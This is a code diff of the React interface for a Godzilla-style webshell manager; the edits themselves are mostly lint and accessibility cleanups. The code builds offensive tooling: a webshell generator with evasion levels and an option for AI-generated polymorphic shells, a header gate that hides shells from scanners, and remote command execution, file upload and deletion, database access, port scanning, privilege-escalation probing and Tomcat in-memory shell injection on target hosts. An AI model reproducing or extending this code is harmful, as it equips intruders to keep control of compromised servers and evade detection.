@@ -1,5 +1,7 @@
 "use client";
 
+import React from "react";
+
 // webshell-console.tsx — Godzilla-style webshell manager UI:
 //   Main window: toolbar (Add/Edit/Delete/Test All/Generate) + target table (checkbox | URL | Password |
 //         Encoder | Script | Notes | Status); double-click a row to open its session window
@@ -9,7 +11,7 @@
 //   File manager: toolbar (Refresh/Upload/Download/New File/New Folder/Rename/Delete) +
 //         path bar + table (Name/Modified/Size)
 //   Command execution: black output area + command rows + cwd, plus shortcut command buttons
-import React from "react";
+import Image from "next/image";
 
 import {
   ArchiveIcon,
@@ -77,7 +79,7 @@ export default function WebshellConsole() {
   const [genOpen, setGenOpen] = React.useState(false);
   const [edit, setEdit] = React.useState<Partial<WSTarget> | null>(null);
   const [checking, setChecking] = React.useState(false);
-  const [reload, setReload] = React.useState(0);
+  const [_reload, setReload] = React.useState(0);
   const searchDeb = React.useRef<ReturnType<typeof setTimeout> | null>(null);
 
   const load = React.useCallback(async (query?: string) => {
@@ -89,8 +91,8 @@ export default function WebshellConsole() {
     }
   }, []);
   React.useEffect(() => {
-    load();
-  }, [load, reload]);
+    void load();
+  }, [load]);
 
   const onSearch = (v: string) => {
     setQ(v);
@@ -214,7 +216,7 @@ export default function WebshellConsole() {
             {targets.map((t) => (
               <tr
                 key={t.id}
-                className={`cursor-pointer border-b border-border/40 hover:bg-muted/40 ${checked.has(t.id) ? "bg-primary/5" : ""}`}
+                className={`cursor-pointer border-border/40 border-b hover:bg-muted/40 ${checked.has(t.id) ? "bg-primary/5" : ""}`}
                 onClick={() => toggle(t.id)}
                 onDoubleClick={() => setSession(t)}
               >
@@ -256,9 +258,11 @@ export default function WebshellConsole() {
                 </td>
                 <td>
                   <span
-                    className={`rounded px-1.5 py-0.5 text-[10px] ${t.alive ? "bg-green-500/15 text-green-600" : t.last_check ? "bg-red-500/15 text-red-500" : "bg-muted text-muted-foreground"}`}
+                    className={`rounded px-1.5 py-0.5 text-[10px] ${t.alive ? "bg-green-500/15 text-green-600" : ""} ${!t.alive && t.last_check ? "bg-red-500/15 text-red-500" : ""} ${!t.alive && !t.last_check ? "bg-muted text-muted-foreground" : ""}`}
                   >
-                    {t.alive ? "Connected" : t.last_check ? "Disconnected" : "Untested"}
+                    {t.alive ? "Connected" : null}
+                    {!t.alive && t.last_check ? "Disconnected" : null}
+                    {!t.alive && !t.last_check ? "Untested" : null}
                   </span>
                 </td>
               </tr>
@@ -272,10 +276,20 @@ export default function WebshellConsole() {
 
       {/* Edit/Add dialog */}
       {edit && (
-        <div className="fixed inset-0 z-50 flex items-center justify-center bg-black/50" onClick={() => setEdit(null)}>
-          <Card className="w-[460px]" onClick={(e) => e.stopPropagation()}>
+        <div
+          role="dialog"
+          aria-modal="true"
+          className="fixed inset-0 z-50 flex items-center justify-center bg-black/50"
+          onClick={(e) => {
+            if (e.target === e.currentTarget) setEdit(null);
+          }}
+          onKeyDown={(e) => {
+            if (e.key === "Escape") setEdit(null);
+          }}
+        >
+          <Card className="w-[460px]">
             <CardContent className="space-y-2 p-3 text-sm">
-              <div className="text-sm font-semibold">{edit.id ? "Edit Target" : "Add Target"}</div>
+              <div className="font-semibold text-sm">{edit.id ? "Edit Target" : "Add Target"}</div>
               <Input
                 placeholder="Name (shown in Notes column)"
                 value={edit.name || ""}
@@ -441,19 +455,29 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
       );
       setGen(r.data);
     } catch (e) {
-      window.alert("Generation failed: " + (e instanceof Error ? e.message : String(e)));
+      window.alert(`Generation failed: ${e instanceof Error ? e.message : String(e)}`);
     } finally {
       setBusy(false);
     }
   };
 
   return (
-    <div className="fixed inset-0 z-50 flex items-center justify-center bg-black/50" onClick={onClose}>
-      <Card className="w-[560px]" onClick={(e) => e.stopPropagation()}>
+    <div
+      role="dialog"
+      aria-modal="true"
+      className="fixed inset-0 z-50 flex items-center justify-center bg-black/50"
+      onClick={(e) => {
+        if (e.target === e.currentTarget) onClose();
+      }}
+      onKeyDown={(e) => {
+        if (e.key === "Escape") onClose();
+      }}
+    >
+      <Card className="w-[560px]">
         <CardContent className="space-y-2 p-3 text-sm">
           <div className="flex items-center justify-between">
-            <div className="text-sm font-semibold">Generate Webshell (Godzilla generator)</div>
-            <button onClick={onClose}>
+            <div className="font-semibold text-sm">Generate Webshell (Godzilla generator)</div>
+            <button type="button" onClick={onClose}>
               <XIcon className="size-4" />
             </button>
           </div>
@@ -505,7 +529,7 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
                 : "Script carrier: Generates a standard webshell with support for all plugin features"}
             </div>
           </div>
-          <label className="flex items-center gap-2 text-xs text-muted-foreground">
+          <label className="flex items-center gap-2 text-muted-foreground text-xs">
             <input type="checkbox" checked={aiMode} onChange={(e) => setAiMode(e.target.checked)} />
             AI generation (the LLM creates a structurally unique polymorphic webshell each time; Godzilla settings apply
             only to the T0 generator)
@@ -529,7 +553,7 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
               onChange={(e) => setGateValue(e.target.value)}
             />
           </div>
-          <label className="flex items-center gap-1.5 text-xs">
+          <div className="flex items-center gap-1.5 text-xs">
             {"Evasion level:"}
             <span className="flex gap-1">
               {[
@@ -538,6 +562,7 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
                 { v: 2, label: "Advanced" },
               ].map((o) => (
                 <button
+                  type="button"
                   key={o.v}
                   className={`rounded border px-2 py-0.5 ${evasiveLevel === o.v ? "border-blue-500 bg-blue-500/10 font-semibold" : "hover:bg-muted/50"}`}
                   onClick={() => setEvasiveLevel(o.v)}
@@ -550,18 +575,19 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
               Standard: concatenation, randomized variables, disguised comments, and include chains; advanced: adds junk
               code, equivalent API substitutions, and chr construction.
             </div>
-          </label>
+          </div>
           <div className="text-[11px] text-muted-foreground">
             Header gate: returns 404 when the required header is missing to deter scanners. When connecting to a target,
             add the matching header to “Extra headers JSON.”
           </div>
           <Button size="sm" onClick={run} disabled={busy}>
-            <PlayIcon className="mr-1 size-4" />{" "}
-            {busy ? (aiMode ? "Generating with AI (about 30–60 seconds)…" : "Generating…") : "Generate"}
+            <PlayIcon className="mr-1 size-4" /> {busy && aiMode ? "Generating with AI (about 30–60 seconds)…" : null}
+            {busy && !aiMode ? "Generating…" : null}
+            {!busy ? "Generate" : null}
           </Button>
           {gen && (
             <div className="space-y-1">
-              <div className="flex items-center justify-between text-xs text-muted-foreground">
+              <div className="flex items-center justify-between text-muted-foreground text-xs">
                 <span>
                   Saved {gen.path} ({gen.size} bytes)
                 </span>
@@ -668,7 +694,7 @@ function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => v
     <div className="fixed inset-0 z-50 flex items-center justify-center bg-black/70 p-4">
       <div className="flex h-full w-full max-w-[1280px] flex-col overflow-hidden rounded-lg border border-zinc-700 bg-zinc-900 text-zinc-200 shadow-2xl">
         {/* Title bar */}
-        <div className="flex items-center gap-2 border-b border-zinc-700 bg-zinc-800 px-3 py-2 text-sm">
+        <div className="flex items-center gap-2 border-zinc-700 border-b bg-zinc-800 px-3 py-2 text-sm">
           <span className="flex gap-1.5">
             <span className="size-3 rounded-full bg-red-500" />
             <span className="size-3 rounded-full bg-yellow-500" />
@@ -677,22 +703,28 @@ function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => v
           <span className="ml-2 font-semibold text-zinc-100">{target.name || target.url}</span>
           <span className="font-mono text-[11px] text-zinc-400">
             {target.script_type} · {target.encoder}
-            {target.carrier ? " · " + target.carrier : ""}
-            {target.disguise ? " · " + target.disguise : ""} · {target.url}
+            {target.carrier ? ` · ${target.carrier}` : ""}
+            {target.disguise ? ` · ${target.disguise}` : ""} · {target.url}
           </span>
           <span
             className={`ml-2 rounded px-1.5 text-[10px] ${target.alive ? "bg-green-500/20 text-green-400" : "bg-zinc-700 text-zinc-400"}`}
           >
             {target.alive ? "Connected" : "Unverified"}
           </span>
-          <button className="ml-auto text-zinc-400 hover:text-red-400" onClick={onClose} title="Disconnect session">
+          <button
+            type="button"
+            className="ml-auto text-zinc-400 hover:text-red-400"
+            onClick={onClose}
+            title="Disconnect session"
+          >
             <XIcon className="size-4" />
           </button>
         </div>
         {/* Action bar (Godzilla session top bar) */}
-        <div className="flex flex-wrap gap-1 border-b border-zinc-700 bg-zinc-800/60 px-2 py-1.5">
+        <div className="flex flex-wrap gap-1 border-zinc-700 border-b bg-zinc-800/60 px-2 py-1.5">
           {panels.map((p) => (
             <button
+              type="button"
               key={p.key}
               className={`flex items-center gap-1 rounded px-2.5 py-1.5 text-xs ${panel === p.key ? "bg-blue-600 font-semibold text-white" : "text-zinc-300 hover:bg-zinc-700"}`}
               onClick={() => setPanel(p.key)}
@@ -728,7 +760,7 @@ function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => v
 const DInput = (props: React.InputHTMLAttributes<HTMLInputElement>) => (
   <input
     {...props}
-    className={`rounded border border-zinc-700 bg-zinc-800 px-2 py-1 font-mono text-xs text-zinc-200 placeholder:text-zinc-500 outline-none focus:border-blue-500 ${props.className || ""}`}
+    className={`rounded border border-zinc-700 bg-zinc-800 px-2 py-1 font-mono text-xs text-zinc-200 outline-none placeholder:text-zinc-500 focus:border-blue-500 ${props.className || ""}`}
   />
 );
 const DBtn = ({ children, ...props }: React.ButtonHTMLAttributes<HTMLButtonElement>) => (
@@ -740,7 +772,7 @@ const DBtn = ({ children, ...props }: React.ButtonHTMLAttributes<HTMLButtonEleme
   </button>
 );
 const DPre = ({ children }: { children: React.ReactNode }) => (
-  <pre className="overflow-auto whitespace-pre-wrap rounded border border-zinc-700 bg-black/60 p-2 font-mono text-[11px] leading-relaxed text-zinc-300">
+  <pre className="overflow-auto whitespace-pre-wrap rounded border border-zinc-700 bg-black/60 p-2 font-mono text-[11px] text-zinc-300 leading-relaxed">
     {children}
   </pre>
 );
@@ -798,7 +830,7 @@ function InfoPanel({ target }: { target: WSTarget }) {
   const probe = async () => {
     const phpCmd = 'echo "PHP_OS=".PHP_OS."; PHPVER=".PHP_VERSION;';
     const r = await exec("exec", { cmd: target.script_type === "php" ? phpCmd : "uname -a; id; whoami" });
-    setInfo(r.ok ? r.output : "[Failed] " + r.error);
+    setInfo(r.ok ? r.output : `[Failed] ${r.error}`);
   };
   // Privilege escalation analysis: the backend runs a set of read-only queries, structures them, and returns plain text for direct display
   const privesc = async () => {
@@ -807,7 +839,7 @@ function InfoPanel({ target }: { target: WSTarget }) {
       const r = await api.webshellPrivesc({ target_id: target.id });
       setInfo(r.data?.text || "(No results)");
     } catch (e) {
-      setInfo("[Failed] " + (e instanceof Error ? e.message : String(e)));
+      setInfo(`[Failed] ${e instanceof Error ? e.message : String(e)}`);
     } finally {
       setBusy2(false);
     }
@@ -858,7 +890,7 @@ function CmdPanel({ target }: { target: WSTarget }) {
     setOut((o) => `${o}${o ? "\n" : ""}$ ${command}\n`);
     const r = await exec("exec", { cmd: command, cwd });
     if (r.cwd) setCwd(r.cwd);
-    setOut((o) => o + (r.ok ? r.output : "[Error] " + r.error) + "\n");
+    setOut((o) => `${o + (r.ok ? r.output : `[Error] ${r.error}`)}\n`);
     hist.current.push(command);
     hidx.current = -1;
     setCmd("");
@@ -874,6 +906,7 @@ function CmdPanel({ target }: { target: WSTarget }) {
       <div className="flex flex-wrap gap-1">
         {quick.map((c) => (
           <button
+            type="button"
             key={c}
             className="rounded border border-zinc-700 bg-zinc-800 px-1.5 py-0.5 font-mono text-[10px] text-zinc-400 hover:text-zinc-100"
             onClick={() => run(c)}
@@ -883,7 +916,7 @@ function CmdPanel({ target }: { target: WSTarget }) {
           </button>
         ))}
       </div>
-      <pre className="min-h-0 flex-1 overflow-auto whitespace-pre-wrap rounded border border-zinc-700 bg-black p-2 font-mono text-[11px] leading-relaxed text-green-400">
+      <pre className="min-h-0 flex-1 overflow-auto whitespace-pre-wrap rounded border border-zinc-700 bg-black p-2 font-mono text-[11px] text-green-400 leading-relaxed">
         {out || "(Commands run on the target host; the working directory is tracked automatically.)"}
       </pre>
       <div className="flex items-center gap-1">
@@ -897,7 +930,7 @@ function CmdPanel({ target }: { target: WSTarget }) {
           disabled={busy}
           onChange={(e) => setCmd(e.target.value)}
           onKeyDown={(e) => {
-            if (e.key === "Enter") run();
+            if (e.key === "Enter") void run();
             if (e.key === "ArrowUp") {
               e.preventDefault();
               const h = hist.current;
@@ -945,36 +978,39 @@ function FilesPanel({ target }: { target: WSTarget }) {
   const { busy, exec } = useRunner(target);
   const supported = ["php", "jsp", "jspx", "py", "node"].includes(target.script_type);
 
-  const ls = async (p?: string) => {
-    setErr("");
-    const dest = p ?? cwd;
-    const r = await exec("list", { path: dest });
-    if (!r.ok) {
-      setErr(r.error);
-      setRows([]);
-      return;
-    }
-    try {
-      const arr = JSON.parse(r.output.trim()) as FileRow[];
-      arr.sort((a, b) => (b.is_dir ? 1 : 0) - (a.is_dir ? 1 : 0) || a.name.localeCompare(b.name));
-      setRows(arr);
-      const nc = r.cwd || dest || "";
-      setCwd(nc);
-      setPathInput(nc);
-    } catch {
-      setErr("Failed to parse directory: " + r.output.slice(0, 200));
-    }
-  };
+  const ls = React.useCallback(
+    async (p?: string) => {
+      setErr("");
+      const dest = p ?? cwd;
+      const r = await exec("list", { path: dest });
+      if (!r.ok) {
+        setErr(r.error);
+        setRows([]);
+        return;
+      }
+      try {
+        const arr = JSON.parse(r.output.trim()) as FileRow[];
+        arr.sort((a, b) => (b.is_dir ? 1 : 0) - (a.is_dir ? 1 : 0) || a.name.localeCompare(b.name));
+        setRows(arr);
+        const nc = r.cwd || dest || "";
+        setCwd(nc);
+        setPathInput(nc);
+      } catch {
+        setErr(`Failed to parse directory: ${r.output.slice(0, 200)}`);
+      }
+    },
+    [cwd, exec],
+  );
 
   React.useEffect(() => {
-    if (supported) ls();
-  }, [supported]); // eslint-disable-line react-hooks/exhaustive-deps
+    if (supported) void ls();
+  }, [supported, ls]);
 
-  const jpath = (n: string) => (cwd ? cwd.replace(/\/+$/, "") + "/" : "") + n;
+  const jpath = (n: string) => (cwd ? `${cwd.replace(/\/+$/, "")}/` : "") + n;
 
   const read = async (f: FileRow) => {
     const r = await exec("read", { path: jpath(f.name) });
-    if (!r.ok) return void window.alert("Read failed: " + r.error);
+    if (!r.ok) return void window.alert(`Read failed: ${r.error}`);
     const text = r.data_b64 ? atob(r.data_b64) : "";
     const clean = text.slice(0, 2000);
     const bad = Array.from(clean).filter((ch) => {
@@ -1004,7 +1040,7 @@ function FilesPanel({ target }: { target: WSTarget }) {
     if (!window.confirm(`Delete ${f.is_dir ? "directory" : "file"} ${f.name}?`)) return;
     const r = await exec("delete", { path: jpath(f.name) });
     if (!r.ok) return void window.alert(r.error);
-    ls();
+    await ls();
   };
 
   const rename = async (f: FileRow) => {
@@ -1012,7 +1048,7 @@ function FilesPanel({ target }: { target: WSTarget }) {
     if (!n || n === f.name) return;
     const r = await exec("rename", { path: jpath(f.name), new_path: jpath(n) });
     if (!r.ok) return void window.alert(r.error);
-    ls();
+    await ls();
   };
 
   const mkdir = async () => {
@@ -1020,7 +1056,7 @@ function FilesPanel({ target }: { target: WSTarget }) {
     if (!n) return;
     const r = await exec("mkdir", { path: jpath(n) });
     if (!r.ok) return void window.alert(r.error);
-    ls();
+    await ls();
   };
 
   const touch = async () => {
@@ -1028,7 +1064,7 @@ function FilesPanel({ target }: { target: WSTarget }) {
     if (!n) return;
     const r = await exec("write", { path: jpath(n), content: "" });
     if (!r.ok) return void window.alert(r.error);
-    ls();
+    await ls();
   };
 
   const upload = async () => {
@@ -1043,8 +1079,8 @@ function FilesPanel({ target }: { target: WSTarget }) {
         fr.readAsDataURL(f);
       });
       const r = await exec("write", { path: jpath(f.name), content_b64: b64 });
-      if (!r.ok) return void window.alert("Upload failed: " + r.error);
-      ls();
+      if (!r.ok) return void window.alert(`Upload failed: ${r.error}`);
+      await ls();
     };
     inp.click();
   };
@@ -1092,12 +1128,12 @@ function FilesPanel({ target }: { target: WSTarget }) {
           value={pathInput}
           onChange={(e) => setPathInput(e.target.value)}
           onKeyDown={(e) => {
-            if (e.key === "Enter") ls(pathInput);
+            if (e.key === "Enter") void ls(pathInput);
           }}
           placeholder="Path (press Enter to navigate)"
         />
       </div>
-      {err && <div className="rounded border border-red-800 bg-red-950/50 p-1.5 text-xs text-red-400">{err}</div>}
+      {err && <div className="rounded border border-red-800 bg-red-950/50 p-1.5 text-red-400 text-xs">{err}</div>}
       {/* Table */}
       <div className="min-h-0 flex-1 overflow-auto rounded border border-zinc-700">
         <table className="w-full text-xs">
@@ -1119,7 +1155,7 @@ function FilesPanel({ target }: { target: WSTarget }) {
             {rows.map((f) => (
               <tr
                 key={f.name}
-                className={`cursor-pointer border-b border-zinc-800 hover:bg-zinc-800/70 ${selFile?.name === f.name ? "bg-blue-900/30" : ""}`}
+                className={`cursor-pointer border-zinc-800 border-b hover:bg-zinc-800/70 ${selFile?.name === f.name ? "bg-blue-900/30" : ""}`}
                 onClick={() => setSelFile(f)}
                 onDoubleClick={() => (f.is_dir ? ls(jpath(f.name)) : read(f))}
               >
@@ -1194,7 +1230,7 @@ function DBPanel({ target }: { target: WSTarget }) {
       }
       setResult({ columns: j.columns || [], rows: j.rows || [], affected: j.affected });
     } catch {
-      setErr("Parse failed: " + r.output.slice(0, 300));
+      setErr(`Parse failed: ${r.output.slice(0, 300)}`);
     }
   };
   const probe = async () => {
@@ -1210,7 +1246,10 @@ function DBPanel({ target }: { target: WSTarget }) {
           value={cfg.db_type}
           onChange={(e) => {
             const t = e.target.value;
-            setCfg({ ...cfg, db_type: t, port: t === "mysql" ? "3306" : t === "pgsql" ? "5432" : cfg.port });
+            let port = cfg.port;
+            if (t === "mysql") port = "3306";
+            else if (t === "pgsql") port = "5432";
+            setCfg({ ...cfg, db_type: t, port });
           }}
         >
           <option value="mysql">mysql</option>
@@ -1242,6 +1281,7 @@ function DBPanel({ target }: { target: WSTarget }) {
       <div className="flex gap-1">
         {["SHOW DATABASES", "SHOW TABLES", "SELECT version()", "SELECT user()"].map((s) => (
           <button
+            type="button"
             key={s}
             className="rounded border border-zinc-700 bg-zinc-800 px-1.5 py-0.5 font-mono text-[10px] text-zinc-400 hover:text-zinc-100"
             onClick={() => setSql(s)}
@@ -1263,7 +1303,7 @@ function DBPanel({ target }: { target: WSTarget }) {
         <PlayIcon className="size-3.5" /> Run
       </DBtn>
       {err && (
-        <div className="rounded border border-amber-800 bg-amber-950/40 p-1.5 font-mono text-xs text-amber-400">
+        <div className="rounded border border-amber-800 bg-amber-950/40 p-1.5 font-mono text-amber-400 text-xs">
           {err}
         </div>
       )}
@@ -1280,8 +1320,8 @@ function DBPanel({ target }: { target: WSTarget }) {
               </tr>
             </thead>
             <tbody>
-              {result.rows.map((row, i) => (
-                <tr key={i} className="border-b border-zinc-800">
+              {result.rows.map((row) => (
+                <tr key={result.columns.map((c) => String(row[c])).join("|")} className="border-zinc-800 border-b">
                   {result.columns.map((c) => (
                     <td key={c} className="truncate py-1 pl-2 font-mono text-zinc-300" title={String(row[c])}>
                       {String(row[c])}
@@ -1314,7 +1354,7 @@ function NetPanel({ target }: { target: WSTarget }) {
 
   const scan = async () => {
     const r = await ext("net_scan", { scan_host: host, scan_ports: ports });
-    if (!r.ok) return setOut("[Failed] " + r.error);
+    if (!r.ok) return setOut(`[Failed] ${r.error}`);
     try {
       const j = JSON.parse(r.output.trim());
       setOut(`Target ${j.host} open ports: ${(j.open || []).join(", ") || "None"}`);
@@ -1326,7 +1366,7 @@ function NetPanel({ target }: { target: WSTarget }) {
     // The Java carrier reads /proc/net/tcp directly (or netstat -ano), so the target needs no netstat installed
     if (target.carrier === "java") {
       const r = await ext("net_list", {});
-      if (!r.ok) return setOut("[Failed] " + r.error);
+      if (!r.ok) return setOut(`[Failed] ${r.error}`);
       try {
         const rows = JSON.parse(r.output.trim()) as { proto: string; local: string; remote: string; state: string }[];
         setOut(
@@ -1345,7 +1385,7 @@ function NetPanel({ target }: { target: WSTarget }) {
     const r = await exec("exec", {
       cmd: target.script_type === "php" ? "netstat -antp 2>/dev/null || netstat -an" : "netstat -ano",
     });
-    setOut(r.ok ? r.output : "[Failed] " + r.error);
+    setOut(r.ok ? r.output : `[Failed] ${r.error}`);
   };
 
   return (
@@ -1378,7 +1418,7 @@ function ProcPanel({ target }: { target: WSTarget }) {
     // other script languages have no matching plugin and fall back to ps/tasklist
     if (target.script_type === "php" || target.carrier === "java") {
       const r = await ext("proc_list", {});
-      if (!r.ok) return setRaw("[Failed] " + r.error);
+      if (!r.ok) return setRaw(`[Failed] ${r.error}`);
       try {
         const j = JSON.parse(r.output.trim());
         setRows(
@@ -1394,7 +1434,7 @@ function ProcPanel({ target }: { target: WSTarget }) {
       }
     } else {
       const r = await exec("exec", { cmd: "tasklist 2>/dev/null || ps aux" });
-      setRaw(r.ok ? r.output : "[Failed] " + r.error);
+      setRaw(r.ok ? r.output : `[Failed] ${r.error}`);
     }
   };
 
@@ -1414,8 +1454,8 @@ function ProcPanel({ target }: { target: WSTarget }) {
               </tr>
             </thead>
             <tbody>
-              {rows.map((p, i) => (
-                <tr key={i} className="border-b border-zinc-800">
+              {rows.map((p) => (
+                <tr key={`${p.pid}-${p.name}`} className="border-zinc-800 border-b">
                   <td className="py-1 pl-2 font-mono text-zinc-300">{p.pid}</td>
                   <td className="font-mono text-zinc-200">{p.name}</td>
                   <td className="text-zinc-500">{p.mem || p.state || "-"}</td>
@@ -1424,11 +1464,9 @@ function ProcPanel({ target }: { target: WSTarget }) {
             </tbody>
           </table>
         </div>
-      ) : raw ? (
-        <DPre>{raw}</DPre>
-      ) : (
-        <div className="py-6 text-center text-xs text-zinc-500">(Click Refresh to load)</div>
-      )}
+      ) : null}
+      {!rows && raw ? <DPre>{raw}</DPre> : null}
+      {!rows && !raw ? <div className="py-6 text-center text-xs text-zinc-500">(Click Refresh to load)</div> : null}
     </div>
   );
 }
@@ -1448,22 +1486,22 @@ function MemshellPanel({ target }: { target: WSTarget }) {
       gate_header: gateHeader,
       gate_value: gateValue,
     });
-    setOut(r.ok ? r.output : "[Failed] " + r.error);
+    setOut(r.ok ? r.output : `[Failed] ${r.error}`);
   };
   const list = async () => {
     const r = await ext("memshell_list", {});
-    setOut(r.ok ? r.output : "[Failed] " + r.error);
+    setOut(r.ok ? r.output : `[Failed] ${r.error}`);
   };
   const remove = async () => {
     const n = window.prompt("Filter name to remove", filterName);
     if (!n) return;
     const r = await ext("memshell_del", { filter_name: n });
-    setOut(r.ok ? r.output : "[Failed] " + r.error);
+    setOut(r.ok ? r.output : `[Failed] ${r.error}`);
   };
 
   return (
     <div className="space-y-2 text-sm">
-      <div className="rounded border border-amber-800 bg-amber-950/40 p-2 text-xs text-amber-400">
+      <div className="rounded border border-amber-800 bg-amber-950/40 p-2 text-amber-400 text-xs">
         Tomcat Filter Memory Shell (godzilla style): after injection it lives in memory with no file on disk and
         disappears on restart. Trigger: request any URL with <code>{`Header: ${gateHeader}: ${gateValue}`}</code> and
         add <code>?cmd=command</code>. Authorized testing only.
@@ -1496,7 +1534,7 @@ function ServletPanel({ target }: { target: WSTarget }) {
   const { busy, ext } = useRunner(target);
   const list = async () => {
     const r = await ext("servlet_list", {});
-    setOut(r.ok ? r.output : "[Failed] " + r.error);
+    setOut(r.ok ? r.output : `[Failed] ${r.error}`);
   };
   return (
     <div className="space-y-2 text-sm">
@@ -1526,7 +1564,7 @@ function JarPanel({ target }: { target: WSTarget }) {
         fr.readAsDataURL(f);
       });
       const r = await ext("jar_load", { jar_b64: b64 });
-      setOut(r.ok ? r.output : "[Failed] " + r.error);
+      setOut(r.ok ? r.output : `[Failed] ${r.error}`);
     };
     inp.click();
   };
@@ -1567,9 +1605,15 @@ function ShotPanel({ target }: { target: WSTarget }) {
       </DBtn>
       {img && (
         <div>
-          {/* eslint-disable-next-line @next/next/no-img-element */}
-          <img src={img} alt="Target screen" className="max-h-96 rounded border border-zinc-700" />
-          <a href={img} download="screenshot.png" className="text-xs text-blue-400 hover:underline">
+          <Image
+            src={img}
+            alt="Target screen"
+            width={800}
+            height={600}
+            unoptimized
+            className="max-h-96 w-auto rounded border border-zinc-700"
+          />
+          <a href={img} download="screenshot.png" className="text-blue-400 text-xs hover:underline">
             Download PNG
           </a>
         </div>
@@ -1588,9 +1632,9 @@ function ShotPanel({ target }: { target: WSTarget }) {
 function deriveDst(op: "zip" | "unzip", src: string): string {
   const clean = src.replace(/[\\/]+$/, "");
   if (!clean) return "";
-  if (op === "zip") return clean + ".zip";
+  if (op === "zip") return `${clean}.zip`;
   const stripped = clean.replace(/\.(zip|jar|war|tar|gz|tgz|7z)$/i, "");
-  return stripped !== clean ? stripped : clean + "_out";
+  return stripped !== clean ? stripped : `${clean}_out`;
 }
 
 function ZipPanel({ target }: { target: WSTarget }) {
@@ -1612,7 +1656,7 @@ function ZipPanel({ target }: { target: WSTarget }) {
     if (!dst.trim()) setDst(d);
     setLastOp(op);
     const r = await ext(op, { src_path: s, dst_path: d });
-    setOut(r.ok ? r.output : "[Failed] " + r.error);
+    setOut(r.ok ? r.output : `[Failed] ${r.error}`);
   };
 
   return (
@@ -1624,7 +1668,7 @@ function ZipPanel({ target }: { target: WSTarget }) {
         Manager panel.
       </div>
       <div className="grid gap-2 md:grid-cols-2">
-        <label className="space-y-1">
+        <div className="space-y-1">
           <span className="text-[11px] text-zinc-400">Source path</span>
           <DInput
             value={src}
@@ -1632,8 +1676,8 @@ function ZipPanel({ target }: { target: WSTarget }) {
             placeholder="/var/www/html or /tmp/site.zip"
             className="w-full"
           />
-        </label>
-        <label className="space-y-1">
+        </div>
+        <div className="space-y-1">
           <span className="text-[11px] text-zinc-400">Target path (leave empty to derive)</span>
           <DInput
             value={dst}
@@ -1641,7 +1685,7 @@ function ZipPanel({ target }: { target: WSTarget }) {
             placeholder={src ? deriveDst("zip", src) : "/tmp/site.zip or /tmp/out"}
             className="w-full"
           />
-        </label>
+        </div>
       </div>
       <div className="flex flex-wrap gap-1">
         <DBtn onClick={() => run("zip")} disabled={busy}>
@@ -1674,12 +1718,12 @@ function PHPToolPanel({ target }: { target: WSTarget }) {
   const { busy, ext } = useRunner(target);
   const run = async (op: string) => {
     const r = await ext(op, {});
-    setOut(r.ok ? r.output : "[Failed] " + r.error);
+    setOut(r.ok ? r.output : `[Failed] ${r.error}`);
   };
   const scan = async () => {
     const root = window.prompt("Scan root directory (blank = DOCUMENT_ROOT)", "");
     const r = await ext("php_scan", { src_path: root || "" });
-    setOut(r.ok ? r.output : "[Failed] " + r.error);
+    setOut(r.ok ? r.output : `[Failed] ${r.error}`);
   };
   return (
     <div className="space-y-2 text-sm">
